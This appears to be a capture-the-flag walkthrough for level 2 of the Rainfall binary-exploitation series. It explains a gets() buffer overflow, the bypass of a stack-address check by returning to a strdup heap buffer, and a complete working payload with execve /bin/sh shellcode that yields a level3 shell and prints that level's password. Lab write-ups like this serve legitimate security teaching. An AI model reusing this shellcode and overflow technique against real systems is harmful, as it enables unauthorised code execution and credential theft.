@@ -1,0 +1,204 @@
+# Walkthrough Level2
+
+## Introduction
+Level2 escalates the complexity of the Rainfall series. Where Level1 offered a direct return-address hijack into a ready-made function, Level2 adds a deliberate stack protection check that blocks the most obvious approach — pushing us toward a heap-based shellcode strategy instead.
+
+
+## Security Checks
+Running `checksec` confirms the binary is almost entirely unprotected:
+
+```bash
+level2@RainFall:~$ checksec --file level2 
+RELRO           STACK CANARY      NX            PIE             RPATH      RUNPATH      FILE
+No RELRO        No canary found   NX disabled   No PIE          No RPATH   No RUNPATH   level2
+
+```
+**Key observations:**
+```
+> **No RELRO** : GOT entries are writable — overwrite attacks against the Global Offset Table are viable.
+
+> **No stack canary** : The return address is fully exposed to overflow.
+
+> **NX disabled** : The stack is executable, but the protection check in this level pushes us to the heap instead.
+
+> **No PIE** : Fixed memory addresses make the heap location predictable via `ltrace`.
+```
+### Analyzing `level2`
+
+```
+-rwsr-s---+ 1 level3 users 5403 Mar  6  2016 level2
+```
+
+Both SUID and SGID are set — execution inherits `level3`'s identity. Any successful exploit here hands us the next level's credentials.
+
+## Debugging
+### Simple run
+```
+level2@RainFall:~$ ./level2 
+hello world
+hello world
+
+```
+The binary reads from stdin and echoes whatever it receives. Nothing unusual — until we start probing the internals.
+
+### With GDB (peda)
+```bash
+gdb level2
+b main  
+disassemble  
+```
+**Output:** 
+```
+Dump of assembler code for function main:
+   0x0804853f <+0>:	push   ebp
+   0x08048540 <+1>:	mov    ebp,esp
+=> 0x08048542 <+3>:	and    esp,0xfffffff0
+   0x08048545 <+6>:	call   0x80484d4 <p>
+   0x0804854a <+11>:	leave  
+   0x0804854b <+12>:	ret    
+End of assembler dump.
+```
+`main` is a one-liner — it immediately delegates to function `p`. Let's follow it there:
+```
+disassemble p
+```
+**output:**
+```
+Dump of assembler code for function p:
+   0x080484d4 <+0>:	push   ebp
+   0x080484d5 <+1>:	mov    ebp,esp
+   0x080484d7 <+3>:	sub    esp,0x68
+   0x080484da <+6>:	mov    eax,ds:0x8049860
+   0x080484df <+11>:	mov    DWORD PTR [esp],eax
+   0x080484e2 <+14>:	call   0x80483b0 <fflush@plt>
+   0x080484e7 <+19>:	lea    eax,[ebp-0x4c]
+   0x080484ea <+22>:	mov    DWORD PTR [esp],eax
+   0x080484ed <+25>:	call   0x80483c0 <gets@plt>
+   0x080484f2 <+30>:	mov    eax,DWORD PTR [ebp+0x4]
+   0x080484f5 <+33>:	mov    DWORD PTR [ebp-0xc],eax
+   0x080484f8 <+36>:	mov    eax,DWORD PTR [ebp-0xc]
+   0x080484fb <+39>:	and    eax,0xb0000000
+   0x08048500 <+44>:	cmp    eax,0xb0000000
+   0x08048505 <+49>:	jne    0x8048527 <p+83>
+   0x08048507 <+51>:	mov    eax,0x8048620
+   0x0804850c <+56>:	mov    edx,DWORD PTR [ebp-0xc]
+   0x0804850f <+59>:	mov    DWORD PTR [esp+0x4],edx
+   0x08048513 <+63>:	mov    DWORD PTR [esp],eax
+   0x08048516 <+66>:	call   0x80483a0 <printf@plt>
+   0x0804851b <+71>:	mov    DWORD PTR [esp],0x1
+   0x08048522 <+78>:	call   0x80483d0 <_exit@plt>
+   0x08048527 <+83>:	lea    eax,[ebp-0x4c]
+   0x0804852a <+86>:	mov    DWORD PTR [esp],eax
+   0x0804852d <+89>:	call   0x80483f0 <puts@plt>
+   0x08048532 <+94>:	lea    eax,[ebp-0x4c]
+   0x08048535 <+97>:	mov    DWORD PTR [esp],eax
+   0x08048538 <+100>:	call   0x80483e0 <strdup@plt>
+   0x0804853d <+105>:	leave  
+   0x0804853e <+106>:	ret    
+End of assembler dump.
+```
+### Analysis of Function `p`
+
+#### **Identifying the Buffer Overflow**
+Function `p` calls `gets` at:
+```assembly
+0x080484ed <+25>:	call   0x80483c0 <gets@plt>
+```
+`gets` is inherently dangerous — no bounds check, no size limit, pure unbounded write into `[ebp-0x4c]`.
+
+But the function then performs a check on a value stored at `[ebp-0xc]`:
+```assembly
+0x080484f8 <+36>:	mov    eax,DWORD PTR [ebp-0xc]  ; Load stored value
+0x080484fb <+39>:	and    eax,0xb0000000          ; Mask upper bits
+0x08048500 <+44>:	cmp    eax,0xb0000000          ; Compare with 0xb0000000
+0x08048505 <+49>:	jne    0x8048527 <p+83>        ; If different, continue normal execution
+```
+This is a handcrafted **stack range guard**: if the overwritten return address falls anywhere in the `0xb0000000` region — the typical home of stack memory — the program calls `_exit()` and refuses to continue. Attempting to jump back into the stack is actively blocked.
+
+
+#### **Bypassing the Protection**
+The function later calls:
+```assembly
+0x08048538 <+100>:	call   0x80483e0 <strdup@plt>
+```
+`strdup` allocates fresh memory via `malloc` and returns a heap pointer — well below the `0xb0000000` threshold. Whatever the buffer contains gets duplicated into the heap, and that heap address is what we'll be redirecting execution to.
+
+#### **Exploitation Strategy**
+1. **Overflow the buffer** to seize control of the saved return address.
+2. **Redirect execution into the heap** — specifically to the address returned by `strdup`, where our shellcode will be waiting.
+3. Since `malloc` allocates in the lower address range, it cleanly sidesteps the `0xb0000000` guard.
+
+## **Exploitation**
+
+### Finding the Buffer Offset
+Using **PEDA**, we determine that **80 bytes** reaches the saved EIP. Injecting 80 `A`s followed by `BBBB` confirms it:
+
+```bash
+gdb-peda$ r < <(python -c 'print("A"*80 + "BBBB")')
+```
+
+Output:
+```
+AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAABBBBAAAAAAAAAAAABBBB
+
+Program received signal SIGSEGV, Segmentation fault.
+**Register output:**
+[----------------------------------registers-----------------------------------]
+EAX: 0x804a008 ('A' <repeats 64 times>, "BBBB", 'A' <repeats 12 times>, "BBBB")
+EBX: 0xb7fd0ff4 --> 0x1a4d7c 
+ECX: 0x0 
+EDX: 0xbffff6dc ('A' <repeats 64 times>, "BBBB", 'A' <repeats 12 times>, "BBBB")
+ESI: 0x0 
+EDI: 0x0 
+EBP: 0x41414141 ('AAAA')
+ESP: 0xbffff730 --> 0x8048500 (<p+44>: cmp eax,0xb0000000)
+EIP: 0x42424242 ('BBBB')
+EFLAGS: 0x210282 (carry parity adjust zero SIGN trap INTERRUPT direction overflow)
+```
+
+EIP is `0x42424242`. The overflow offset is confirmed: **80 bytes**.
+
+### Finding the Address in Heap
+We use `ltrace` to observe `strdup`'s return value at runtime:
+
+```bash
+level2@RainFall:~$ ltrace ./level2 
+__libc_start_main(0x804853f, 1, 0xbffff804, 0x8048550, 0x80485c0 <unfinished ...>
+fflush(0xb7fd1a20) = 0
+gets(0xbffff70c, 0, 0, 0xb7e5ec73, 0x80482b5) = 0xbffff70c
+puts("") = 1
+strdup("") = 0x0804a008
++++ exited (status 8) +++
+```
+
+`strdup` hands back `0x0804a008` — that is our shellcode's landing pad in the heap.
+
+### Constructing the Payload
+The payload is assembled from three parts:
+1. The shellcode — a compact 28-byte execve `/bin/sh` stub:
+   ```
+   "\x31\xc0\x50\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89\xe3\x89\xc1\x89\xc2\xb0\x0b\xcd\x80\x31\xc0\x40\xcd\x80"
+   ```
+2. Padding to bridge from the end of the shellcode to the return address: `80 - 28 = 52` bytes of `A`.
+3. The heap address (`0x0804a008`) in little-endian, replacing the saved EIP.
+
+The final payload:
+
+```python
+python -c 'print("\x31\xc0\x50\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89\xe3\x89\xc1\x89\xc2\xb0\x0b\xcd\x80\x31\xc0\x40\xcd\x80" + "A" * 52 + "\x08\xa0\x04\x08")'
+```
+
+### Running the Exploit
+Piping the payload into the binary while keeping stdin alive with `cat`:
+
+```bash
+level2@RainFall:~$ (python -c 'print("\x31\xc0\x50\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89\xe3\x89\xc1\x89\xc2\xb0\x0b\xcd\x80\x31\xc0\x40\xcd\x80" + "A" * (80-28) + "\x08\xa0\x04\x08")'; cat) | ./level2 
+1�Ph//shh/bin����°
+                  1�@̀AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA�
+whoami
+level3
+cat /home/user/level3/.pass            
+492deb0e7d14c4b5695173cca843c4384fe52d0857c2b0718e1a521a4d33ec02
+
+```
+
